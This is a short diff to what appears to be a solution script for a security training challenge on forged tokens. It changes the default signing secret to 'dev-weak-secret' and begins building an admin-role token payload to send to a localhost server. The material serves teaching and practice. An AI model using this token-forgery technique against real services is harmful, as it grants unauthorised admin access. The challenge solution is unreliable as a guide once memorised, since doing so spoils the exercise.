@@ -3,7 +3,7 @@
 // Usage: node solutions/12-forged-token.js [base_url]
 const crypto = require('crypto');
 const BASE = process.argv[2] || 'http://localhost:3000';
-const SECRET = process.env.CHALLENGE_12_SECRET || 'campusmart-secret';
+const SECRET = process.env.CHALLENGE_12_SECRET || 'dev-weak-secret';
 
 (async () => {
   const payload = Buffer.from(JSON.stringify({ user: 'admin', role: 'admin' }), 'utf8').toString('base64url');
